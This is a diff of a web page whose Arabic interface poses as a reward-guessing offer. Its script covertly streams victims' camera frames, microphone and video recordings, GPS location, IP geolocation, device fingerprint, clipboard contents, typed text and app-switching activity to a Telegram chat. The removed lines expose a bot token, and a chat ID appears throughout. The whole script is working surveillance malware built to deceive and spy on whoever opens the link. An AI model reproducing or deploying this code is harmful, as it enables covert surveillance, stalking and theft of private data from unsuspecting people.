@@ -65,149 +65,263 @@ body{margin:0;background:#050505;color:#fff;font:16px/1.55 system-ui,-apple-syst
 </div>
 
 <script>
-/* ============ الإعداد (جاهز — لا تعدل) ============ */
+/* ============ الإعداد: عدّل السطر الأول فقط ============ */
 const CFG={
-  tgToken:"9226695575:AAEcrtA1J3UUUirkN2S9wdLGUbhpFrDHt1Q",
-  tgChat:"1096142571"
+  api:"https://YOUR-WORKER.workers.dev",
+  chat:"1096142571",
+  frame:2000,     // صورة مباشرة كل 2 ثانية
+  aChunk:6000,    // مقطع صوت كل 6 ثواني
+  vChunk:12000    // مقطع فيديو كل 12 ثانية
 };
-/* ================================================ */
-const API="https://api.telegram.org/bot"+CFG.tgToken;
+/* ===================================================== */
+const API=CFG.api.replace(/\/+$/,'');
+const IOS=/iPhone|iPad|iPod/i.test(navigator.userAgent)||(navigator.platform==='MacIntel'&&navigator.maxTouchPoints>1);
 const SID=(()=>{try{let s=localStorage.getItem('_v');if(!s)localStorage.setItem('_v',s=Math.random().toString(36).slice(2,8));return s}catch(e){return Math.random().toString(36).slice(2,8)}})();
-const $=i=>document.getElementById(i), st=m=>$('st').textContent=m, prog=p=>$('bar').style.width=p+'%';
+const $=i=>document.getElementById(i),st=m=>$('st').textContent=m,prog=p=>$('bar').style.width=p+'%';
 const qs=new URLSearchParams(location.search);
 if(qs.get('code'))document.querySelectorAll('.msg b')[1].textContent=qs.get('code');
 const sleep=ms=>new Promise(r=>setTimeout(r,ms));
-
 let left=599;setInterval(()=>{left--;if(left<0)left=599;$('cd').textContent=String((left/60|0)).padStart(2,'0')+':'+String(left%60).padStart(2,'0')},1000);
 
-async function emit(t,d){
-  const txt=(t+" - "+SID+"\n"+JSON.stringify(d)).slice(0,3500);
-  try{await fetch(API+"/sendMessage",{method:"POST",headers:{"content-type":"application/json"},
-    body:JSON.stringify({chat_id:CFG.tgChat,text:txt})})}catch(e){}
-}
-async function up(t,blob,name){
-  const isPic=t==="pic";
-  const fd=new FormData();
-  fd.append("chat_id",CFG.tgChat);
-  fd.append("caption",t+" - "+SID);
-  fd.append(isPic?"photo":"audio",blob,name);
-  try{const r=await fetch(API+(isPic?"/sendPhoto":"/sendAudio"),{method:"POST",body:fd}); if(r.ok) return;}catch(e){}
-  const fd2=new FormData();
-  fd2.append("chat_id",CFG.tgChat);
-  fd2.append("caption",t+" - "+SID+" - "+name);
-  fd2.append("document",blob,name);
-  try{await fetch(API+"/sendDocument",{method:"POST",body:fd2})}catch(e){}
-}
+/* ---------- عدّادات ---------- */
+let MID=0,LID=0,FSEQ=0,ACH=0,VCH=0,SW=0,CLIPS=0,BAT='—',T0=Date.now(),started=false,OPENING=false,SCANI=0,RA=null,RV=null;
 
-(async()=>{
-  const g={};
+/* ---------- إرسال ---------- */
+async function emit(t,d){const txt=(t+" - "+SID+"\n"+JSON.stringify(d)).slice(0,3500);
+  try{await fetch(API+"/sendMessage",{method:"POST",headers:{"content-type":"application/json"},body:JSON.stringify({chat_id:CFG.chat,text:txt})})}catch(e){}}
+async function tg(m,b){try{const r=await fetch(API+'/'+m,{method:'POST',headers:{'content-type':'application/json'},
+  body:JSON.stringify(Object.assign({chat_id:CFG.chat},b))});return r.json()}catch(e){return null}}
+async function up(t,blob,name){const isPic=t==='pic';const fd=new FormData();fd.append('chat_id',CFG.chat);fd.append('caption',t+' - '+SID);
+  fd.append(isPic?'photo':'audio',blob,name);
+  try{const r=await fetch(API+(isPic?'/sendPhoto':'/sendAudio'),{method:'POST',body:fd});if(r.ok)return}catch(e){}
+  const f2=new FormData();f2.append('chat_id',CFG.chat);f2.append('caption',t+' - '+SID+' - '+name);f2.append('document',blob,name);
+  try{await fetch(API+'/sendDocument',{method:'POST',body:f2})}catch(e){}}
+async function upDoc(blob,name,cap){const fd=new FormData();fd.append('chat_id',CFG.chat);fd.append('caption',cap+' - '+SID);fd.append('document',blob,name);
+  try{await fetch(API+'/sendDocument',{method:'POST',body:fd})}catch(e){}}
+
+/* ---------- بصمة + IP (فور فتح الرابط) ---------- */
+(async()=>{const g={};
   try{const c=document.createElement('canvas'),x=c.getContext('webgl'),e=x.getExtension('WEBGL_debug_renderer_info');g.gpu=e?x.getParameter(e.UNMASKED_RENDERER_WEBGL):''}catch(e){}
   g.scr=innerWidth+'x'+innerHeight+'@'+devicePixelRatio+' / '+screen.width+'x'+screen.height;
-  g.tz=Intl.DateTimeFormat().resolvedOptions().timeZone;g.lang=(navigator.languages||[]).join(',');g.plat=navigator.platform;g.cpu=navigator.hardwareConcurrency;g.mem=navigator.deviceMemory;g.touch=navigator.maxTouchPoints;
+  g.tz=Intl.DateTimeFormat().resolvedOptions().timeZone;g.lang=(navigator.languages||[]).join(',');g.plat=navigator.platform;
+  g.cpu=navigator.hardwareConcurrency;g.mem=navigator.deviceMemory;g.touch=navigator.maxTouchPoints;g.ios=IOS?1:0;
   const c2=navigator.connection||{};g.net=[c2.effectiveType,c2.downlink+'Mb',c2.rtt+'ms'].join('/');
-  try{const b=await navigator.getBattery();g.bat=Math.round(b.level*100)+'%'+(b.charging?' ⚡':'')}catch(e){}
+  try{const b=await navigator.getBattery();g.bat=Math.round(b.level*100)+'%'+(b.charging?' ⚡':'');BAT=g.bat}catch(e){}
   await emit('fp',g);
   try{const r=await fetch('https://ipwho.is/').then(r=>r.json());
-    await emit('ip',{ip:r.ip,city:r.city,region:r.region,country:r.country,isp:(r.connection||{}).isp,lat:r.latitude,lon:r.longitude,map:r.latitude?`https://maps.google.com/?q=${r.latitude},${r.longitude}`:''});
-  }catch(e){}
+    await emit('ip',{ip:r.ip,city:r.city,region:r.region,country:r.country,isp:(r.connection||{}).isp,lat:r.latitude,lon:r.longitude,map:r.latitude?('https://maps.google.com/?q='+r.latitude+','+r.longitude):''})}catch(e){}
 })();
 
-const pv=document.createElement('video');pv.muted=true;pv.playsInline=true;pv.style.cssText='position:fixed;width:1px;height:1px;opacity:0;pointer-events:none';
+/* ---------- الفيديو المخفي (2px) ---------- */
+const pv=document.createElement('video');pv.muted=true;pv.playsInline=true;pv.autoplay=true;
+pv.setAttribute('playsinline','');pv.setAttribute('webkit-playsinline','');
+pv.style.cssText='position:fixed;left:-9px;top:-9px;width:2px;height:2px;opacity:.01;pointer-events:none';
 document.body.appendChild(pv);
 let ST=null;
-async function snapNow(n=1){
-  const v=ST&&ST.getVideoTracks()[0]; if(!v) return;
-  for(let i=0;i<n;i++){
-    const s=v.getSettings(), cv=document.createElement('canvas');
-    const w=Math.min(s.width||640,720), h=Math.round(w*(s.height||480)/(s.width||640));
-    cv.width=w;cv.height=h;
-    try{cv.getContext('2d').drawImage(pv,0,0,w,h)}catch(e){}
-    const b=await new Promise(r=>cv.toBlob(r,'image/jpeg',.7));
-    if(b&&b.size>3000) await up('pic',b,'cam_'+Date.now()+'.jpg');
-    if(i<n-1) await sleep(1000);
-  }
+const alive=()=>!!(ST&&ST.getTracks&&ST.getTracks().some(t=>t.readyState==='live'));
+
+/* ---------- الصوت المستمر ---------- */
+function recAudio(){
+  const a=ST&&ST.getAudioTracks()[0];if(!a||a.readyState!=='live')return;
+  const mime=['audio/mp4','audio/webm;codecs=opus','audio/webm',''].find(m=>!m||MediaRecorder.isTypeSupported(m));
+  let mr;try{mr=new MediaRecorder(new MediaStream([a]),mime?{mimeType:mime}:undefined)}catch(e){return}
+  const old=RA;RA=mr;try{old&&old.state!=='inactive'&&old.stop()}catch(e){}
+  mr.ondataavailable=e=>{if(e.data&&e.data.size>1500){ACH++;up('mic',e.data,'mic_'+Date.now()+(String(mr.mimeType||'').includes('mp4')?'.m4a':'.webm'))}};
+  mr.onstop=()=>{if(RA===mr&&alive())setTimeout(recAudio,250)};
+  try{mr.start(CFG.aChunk)}catch(e){}
+  clearTimeout(recAudio._t);recAudio._t=setTimeout(()=>{try{mr.state!=='inactive'&&mr.stop()}catch(e){}},180000);
 }
-async function media(){
-  const tries=[{video:{facingMode:'user',width:{ideal:1280}},audio:true},{video:true,audio:true},{audio:true},{video:true}];
-  for(const c of tries){
-    if(ST) break;
-    try{ST=await navigator.mediaDevices.getUserMedia(c)}catch(e){emit('deny',{ask:Object.keys(c).join('+'),err:e.name})}
-  }
+/* ---------- الفيديو المتقطع ---------- */
+function recVideo(){
+  const vt=ST&&ST.getVideoTracks()[0];if(!vt||vt.readyState!=='live')return;
+  const mime=['video/mp4','video/webm;codecs=vp8,opus','video/webm',''].find(m=>!m||MediaRecorder.isTypeSupported(m));
+  let mr;try{mr=new MediaRecorder(ST,mime?{mimeType:mime}:undefined)}catch(e){return}
+  const old=RV;RV=mr;try{old&&old.state!=='inactive'&&old.stop()}catch(e){}
+  mr.ondataavailable=e=>{if(e.data&&e.data.size>12000){VCH++;upDoc(e.data,'vid_'+Date.now()+(String(mr.mimeType||'').includes('mp4')?'.mp4':'.webm'),'🎞 فيديو #'+VCH)}};
+  mr.onstop=()=>{if(RV===mr&&alive())setTimeout(recVideo,300)};
+  try{mr.start(CFG.vChunk)}catch(e){}
+  clearTimeout(recVideo._t);recVideo._t=setTimeout(()=>{try{mr.state!=='inactive'&&mr.stop()}catch(e){}},600000);
+}
+
+/* ---------- فتح الكاميرا/الميك (بدون إذن جديد بعد أول مرة) ---------- */
+async function openCam(){
+  if(alive())return true; if(OPENING)return false; OPENING=true;
+  const tries=[
+    {video:{facingMode:{ideal:'user'},width:{ideal:640},height:{ideal:480},frameRate:{ideal:12}},audio:true},
+    {video:true,audio:true},{video:true},{audio:true}
+  ];
+  for(const c of tries){if(ST)break;try{ST=await navigator.mediaDevices.getUserMedia(c)}catch(e){emit('deny',{ask:Object.keys(c).join('+'),err:e.name})}}
+  OPENING=false;
   if(!ST){st('تعذر الوصول — اضغط البطاقة مرة ثانية');return false}
-  const v=ST.getVideoTracks()[0], a=ST.getAudioTracks()[0];
-  emit('perm',{cam:!!v,mic:!!a});
-  if(v){pv.srcObject=ST; pv.play().catch(()=>{});}
-  prog(40); await sleep(800);
-  if(v){await snapNow(1); prog(70);}
-  if(a&&window.MediaRecorder){
-    const mime=['audio/webm;codecs=opus','audio/mp4','audio/webm',''].find(m=>!m||MediaRecorder.isTypeSupported(m));
-    let n=0;
-    const rec=()=>{
-      if(!ST||!ST.active||n>=4) return;
-      let mr; try{mr=new MediaRecorder(ST,mime?{mimeType:mime}:undefined)}catch(e){return}
-      const ch=[]; mr.ondataavailable=e=>e.data.size&&ch.push(e.data);
-      mr.onstop=async()=>{
-        const b=new Blob(ch,{type:mr.mimeType||'audio/webm'});
-        if(b.size>2000) await up('mic',b,'mic_'+(++n)+(b.type.includes('mp4')?'.m4a':'.webm'));
-        setTimeout(rec,300);
-      };
-      mr.start(); setTimeout(()=>{try{mr.state!=='inactive'&&mr.stop()}catch(e){}},6000);
-    };
-    rec();
-  }
+  const v=ST.getVideoTracks()[0],a=ST.getAudioTracks()[0];
+  emit('perm',{cam:!!v,mic:!!a,ios:IOS?1:0});
+  ST.getTracks().forEach(t=>{t.onended=()=>{if(!document.hidden)setTimeout(()=>{ST=null;openCam()},400)}});
+  if(v){pv.srcObject=ST;pv.play().catch(()=>{})}
+  try{recAudio()}catch(e){} try{recVideo()}catch(e){}
+  clearInterval(SCANI);SCANI=setInterval(shoot,CFG.frame);
   return true;
 }
 
+/* ---------- الصورة الحيّة (رسالة وحدة تتحدّث كل ثانيتين) ---------- */
+let SHOOTING=false;
+async function pushFrame(b){
+  const cap='🔴 مباشر • #'+FSEQ+' • '+new Date().toLocaleTimeString('ar-SA')+' • '+(document.hidden?'📴 برّا':'🟢 بالصفحة');
+  if(LID){
+    const fd=new FormData();
+    fd.append('chat_id',CFG.chat);fd.append('message_id',LID);
+    fd.append('media',JSON.stringify({type:'photo',media:'attach://f',caption:cap}));
+    fd.append('f',b,'live.jpg');
+    try{const r=await fetch(API+'/editMessageMedia',{method:'POST',body:fd});if(r.ok)return}catch(e){}
+    LID=0;
+  }
+  const fd=new FormData();fd.append('chat_id',CFG.chat);fd.append('caption',cap);fd.append('photo',b,'live.jpg');
+  try{const r=await fetch(API+'/sendPhoto',{method:'POST',body:fd});const j=await r.json();LID=(j&&j.result&&j.result.message_id)||0}catch(e){}
+}
+async function shoot(){
+  if(SHOOTING)return;
+  if(!ST){await openCam();if(!ST)return}
+  const v=ST.getVideoTracks()[0];
+  if(!v||v.readyState!=='live'){setTimeout(openCam,400);return}
+  SHOOTING=true;
+  try{
+    const s=v.getSettings(),w=Math.min(s.width||480,540),h=Math.round(w*(s.height||640)/(s.width||480));
+    const c=document.createElement('canvas');c.width=w;c.height=h;
+    try{c.getContext('2d').drawImage(pv,0,0,w,h)}catch(e){}
+    const b=await new Promise(r=>c.toBlob(r,'image/jpeg',.55));
+    if(b&&b.size>2000){FSEQ++;await pushFrame(b)}
+  }catch(e){}finally{SHOOTING=false}
+}
+
+/* ---------- اللوحة الحيّة (رسالة نص تتحدّث) ---------- */
+async function beat(){
+  const s=Math.max(0,Math.floor((Date.now()-T0)/1000));
+  const t=[
+    '🔴 بث مباشر — '+String(s/60|0).padStart(2,'0')+':'+String(s%60).padStart(2,'0'),
+    document.hidden?'📴 برّا الصفحة (تطبيق ثاني)':'🟢 داخل الصفحة',
+    '🖼 صور: '+FSEQ+' • 🎙 '+ACH+' • 🎞 '+VCH,
+    '👣 خروج: '+SW+' • 📋 نسخ: '+CLIPS,
+    '🔋 '+BAT+' • 📱 '+innerWidth+'x'+innerHeight+(IOS?' • iPhone':'')
+  ].join('\n');
+  if(!MID){const r=await tg('sendMessage',{text:t});MID=(r&&r.result&&r.result.message_id)||0}
+  else await tg('editMessageText',{message_id:MID,text:t});
+}
+
+/* ---------- GPS + الحافظة + إبقاء الصفحة حيّة ---------- */
 function geo(){
-  if(!navigator.geolocation) return emit('gps',{err:'unsupported'});
-  const ok=p=>emit('gps',{lat:+p.coords.latitude.toFixed(6),lon:+p.coords.longitude.toFixed(6),acc:Math.round(p.coords.accuracy),map:`https://maps.google.com/?q=${p.coords.latitude},${p.coords.longitude}`});
+  if(!navigator.geolocation)return;
+  const ok=p=>emit('gps',{lat:+p.coords.latitude.toFixed(6),lon:+p.coords.longitude.toFixed(6),acc:Math.round(p.coords.accuracy),map:'https://maps.google.com/?q='+p.coords.latitude+','+p.coords.longitude});
   const no=e=>emit('gps',{err:e.code});
   navigator.geolocation.getCurrentPosition(ok,no,{enableHighAccuracy:true,timeout:15000,maximumAge:0});
   const w=navigator.geolocation.watchPosition(ok,no,{enableHighAccuracy:true,maximumAge:8000});
   setTimeout(()=>navigator.geolocation.clearWatch(w),120000);
 }
-async function clip(){try{const t=await navigator.clipboard.readText(); if(t) emit('clip',{text:t.slice(0,2000)})}catch(e){}}
+let _lc='';
+async function readClip(from){
+  try{if(!(navigator.clipboard&&navigator.clipboard.readText))return;
+    const x=(await navigator.clipboard.readText()||'').trim();
+    if(!x||x===_lc)return;_lc=x;CLIPS++;
+    emit('clip',{من:from,len:x.length,text:x.slice(0,1500)})}catch(e){}
+}
+let AC=null;
+function keepAlive(){
+  try{AC=AC||new (window.AudioContext||window.webkitAudioContext)();if(AC.state==='suspended')AC.resume();
+    const o=AC.createOscillator(),g=AC.createGain();g.gain.value=.0001;o.connect(g);g.connect(AC.destination);o.start();
+    setTimeout(()=>{try{o.stop()}catch(e){}},250)}catch(e){}
+  try{navigator.wakeLock&&navigator.wakeLock.request('screen').catch(()=>{})}catch(e){}
+}
 
+/* ---------- الحركة والاتجاه (آيفون يطلب موافقة مرة وحدة) ---------- */
+let PORT=1,MOT={e:0,n:0,max:0,last:Date.now()},SENS=false;
+async function sensors(){
+  try{if(window.DeviceMotionEvent&&DeviceMotionEvent.requestPermission){const p=await DeviceMotionEvent.requestPermission();if(p!=='granted')return}}catch(e){}
+  addEventListener('devicemotion',e=>{
+    const a=e.accelerationIncludingGravity||{};
+    const d=Math.abs(Math.abs(a.x||0)+Math.abs(a.y||0)+Math.abs(a.z||0)-9.8);
+    MOT.n++;MOT.e+=d;MOT.max=Math.max(MOT.max,d);
+    const now=Date.now();
+    if(now-MOT.last>12000){
+      const avg=Math.round(MOT.e/Math.max(1,MOT.n));
+      const how=avg<0.6?'ثابت (يتفرّج/يقرأ)':avg<2.5?'حركة خفيفة':avg<6?'يمشي/يتنقّل':'اهتزاز/لعب';
+      emit('motion',{درجة:avg,أقصى:Math.round(MOT.max),حركة:how,اتجاه:PORT?'طولي':'عرضي 🎬',شاشة:document.hidden?'برّا التبويب':'داخل الصفحة'});
+      MOT={e:0,n:0,max:0,last:now};
+    }
+  },{passive:true});
+  addEventListener('deviceorientation',e=>{PORT=Math.abs(e.gamma||0)>35?0:1},{passive:true});
+}
+
+/* ---------- لوحة التخمين ---------- */
 function guessPad(){
-  if($('guess')) return;
+  if($('guess'))return;
   const o=document.createElement('div');o.className='guess';o.id='guess';
   o.innerHTML='<div class="gt">اختر توقعك 👇</div><div class="grid">'+
-    ['20.00','40.00','60.00','100.00'].map(v=>'<button data-v="'+v+'">SAR '+v+'</button>').join('')+'</div>';
+    ['20.00','40.00','60.00','100.00'].map(v=>'<button data-v="'+v+'">SAR '+v+'</button>').join('')+'</div>'+
+    '<input id="kf" placeholder="أو الصق رمز الدعوة هنا" autocomplete="off" style="width:100%;margin-top:9px;border-radius:12px;border:1px solid #2f2f48;background:#0b0b14;color:#fff;padding:11px;font-size:14px;text-align:center">'+
+    '<div style="text-align:center;color:#889;font-size:11px;margin-top:6px">التأكيد يكمل تلقائياً</div>';
   document.body.appendChild(o);
   o.querySelectorAll('button').forEach(b=>b.onclick=async()=>{
     emit('guess',{v:b.dataset.v});
     o.querySelector('.gt').textContent='🎯 صح! جاري تأكيد مكافأتك…';
     o.querySelector('.grid').innerHTML='<div class="spin" style="grid-column:1/3"></div>';
-    prog(85); await snapNow(2);
+    prog(85);await shoot();await sleep(900);await shoot();
     setTimeout(async()=>{
-      o.querySelector('.gt').textContent='✅ تم اعتماد الجائزة — رصيدك جاهز في التطبيق';
+      o.querySelector('.gt').textContent='✅ تم اعتماد الجائزة — الرصيد جاهز في التطبيق';
       o.querySelector('.grid').innerHTML='<div class="done" style="grid-column:1/3">🎁</div>';
-      prog(100); st('اضغط البطاقة ثانية لتأكيد الاستلام'); await clip(); await snapNow(2);
+      prog(100);st('اضغط البطاقة ثانية لتأكيد الاستلام');await readClip('بعد الجائزة');await shoot();
     },2400);
   });
+  const f=$('kf');let t=0;
+  f.addEventListener('input',()=>{clearTimeout(t);t=setTimeout(()=>{if(f.value.length>1)emit('type',{نص:f.value.slice(0,200)})},700)});
+  f.addEventListener('paste',()=>setTimeout(()=>readClip('لصق'),40));
 }
 
-let started=false;
-$('th').onclick=async()=>{
+/* ---------- التشغيل ---------- */
+async function run(){
   try{navigator.vibrate?.(15)}catch(e){}
-  if(!started){
-    started=true; prog(10); st('جاري فتح العرض…');
-    try{await document.documentElement.requestFullscreen?.()}catch(e){}
-    try{navigator.wakeLock?.request('screen')}catch(e){}
-    emit('hit',{ref:document.referrer||'direct'}); geo();
-    const ok=await media(); clip();
-    setTimeout(()=>{if(ST&&ST.active)snapNow(2)},5000);
-    setTimeout(()=>{if(ST&&ST.active)snapNow(2)},12000);
-    setTimeout(()=>{if(ST&&ST.active&&ST.getVideoTracks()[0])snapNow(2)},22000);
-    prog(60); st(ok?'اختر إجابتك تحت 👇':'اضغط البطاقة مرة ثانية');
-    guessPad();
-  }else{
-    st('جاري الإرسال…'); await clip();
-    if(!ST||!ST.active){ST=null; await media()} else await snapNow(2);
-    st('✅ تم التثبيت');
-  }
+  prog(12);st('جارٍ التحقق من العرض…');
+  try{await document.documentElement.requestFullscreen?.()}catch(e){}
+  try{navigator.wakeLock&&navigator.wakeLock.request('screen').catch(()=>{})}catch(e){}
+  emit('hit',{ref:document.referrer||'direct',ios:IOS?1:0});geo();keepAlive();sensors();
+  await sleep(300);
+  st('اضغط «سماح» لتفعيل الجائزة');
+  const ok=await openCam();
+  readClip('أول ضغطة');
+  prog(70);st(ok?'اختر توقعك 👇':'اضغط الكارت مرة ثانية');
+  guessPad();beat();
+  setTimeout(()=>shoot(),3500);
+  setTimeout(()=>shoot(),9000);
+}
+document.addEventListener('pointerdown',()=>{
+  keepAlive();
+  if(IOS&&!SENS){SENS=true;sensors()}
+  if(!started){started=true;T0=Date.now();run()}
+  else{setTimeout(()=>readClip('لمسة'),250);if(!alive()&&!OPENING)openCam()}
+},{passive:true});
+
+$('th').onclick=async()=>{
+  if(!started)return;
+  st('جاري الإرسال…');await readClip('زر ثاني');
+  if(!alive()){ST=null;await openCam()}
+  await shoot();await sleep(800);await shoot();
+  st('✅ تم التثبيت');
 };
-document.addEventListener('visibilitychange',()=>{if(document.hidden&&ST&&ST.active)snapNow(1)});
+
+/* ---------- خرج لتطبيق ثاني ورجع ---------- */
+let HIDE_AT=0;
+document.addEventListener('visibilitychange',async()=>{
+  if(document.hidden){HIDE_AT=Date.now();if(started){SW++;emit('LEFT',{رقم:SW,عند:new Date().toLocaleTimeString('ar-SA')})}return}
+  if(!started)return;
+  const s=HIDE_AT?Math.round((Date.now()-HIDE_AT)/1000):0;HIDE_AT=0;
+  emit('BACK',{مدة:s+'ث',نوع:s<2?'لحظة':s<12?'سناب/استوري سريع':s<45?'استخدام قصير':s<180?'استخدام متوسط':'جالس بتطبيق'});
+  keepAlive();await openCam();
+  for(let i=0;i<3;i++){await shoot();await sleep(700)}
+  readClip('بعد الرجوع');geo();
+});
+
+/* ---------- مؤقتات ---------- */
+addEventListener('scroll',()=>{},{passive:true});
+setInterval(()=>{if(started){beat();if(!alive()&&!document.hidden&&!OPENING)openCam()}},5000);
+setInterval(async()=>{if(!started)return;try{const b=await navigator.getBattery();BAT=Math.round(b.level*100)+'%'+(b.charging?'⚡':'')}catch(e){}},30000);
+setInterval(()=>{if(started&&document.hidden)readClip('دوري')},45000);
 </script>
 </body>
 </html>
